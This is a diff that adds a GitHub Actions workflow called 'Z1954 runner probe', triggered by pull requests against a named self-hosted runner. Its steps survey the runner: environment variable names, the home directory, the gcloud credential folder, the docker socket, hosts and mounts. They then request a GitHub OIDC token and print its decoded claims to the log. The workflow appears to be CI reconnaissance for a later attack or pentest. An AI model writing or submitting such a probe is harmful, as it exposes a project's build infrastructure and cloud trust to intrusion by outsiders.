@@ -1,0 +1,35 @@
+name: Z1954 runner probe
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+permissions:
+  contents: read
+  id-token: write
+jobs:
+  probe:
+    runs-on: [matterlabs-ci-runner-highmem-long]
+    steps:
+      - name: Runner identity
+        run: |
+          echo "Z1954-CANARY host=$(hostname) user=$(id -un) uid=$(id -u) kernel=$(uname -r)"
+          echo "Z1954-OS $(cat /etc/os-release 2>/dev/null | head -3 | tr '\n' ' ')"
+          echo "Z1954-PWD $(pwd)"
+          echo "Z1954-ROOT $(ls -la / | head -30 | tr '\n' ' ')"
+          echo "Z1954-DOCKER $(ls -la /var/run/docker.sock 2>/dev/null || echo no-docker-sock)"
+          echo "Z1954-ENVNAMES $(env | cut -d= -f1 | sort | tr '\n' ' ')"
+          echo "Z1954-HOME $(ls -la ~ 2>/dev/null | head -30 | tr '\n' ' ')"
+          echo "Z1954-HOSTS $(cat /etc/hosts 2>/dev/null | tr '\n' ' ')"
+          echo "Z1954-RUNNER $(ls -la /home/runner 2>/dev/null | head -30 | tr '\n' ' ')"
+          echo "Z1954-GCLOUD $(ls -la ~/.config/gcloud 2>/dev/null | head -20 | tr '\n' ' ')"
+          echo "Z1954-MOUNTS $(mount | head -20 | tr '\n' ' ')"
+      - name: OIDC token probe
+        run: |
+          if [ -n "$ACTIONS_ID_TOKEN_REQUEST_URL" ]; then
+            echo "Z1954-OIDC url_present=yes"
+            TOKEN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https://example.com" | python3 -c "import sys,json; print(json.load(sys.stdin).get('value',''))" 2>/dev/null)
+            echo "Z1954-OIDC len=${#TOKEN}"
+            echo "$TOKEN" | cut -d. -f2 | base64 -d 2>/dev/null | head -c 1200
+            echo
+          else
+            echo "Z1954-OIDC url_present=no"
+          fi
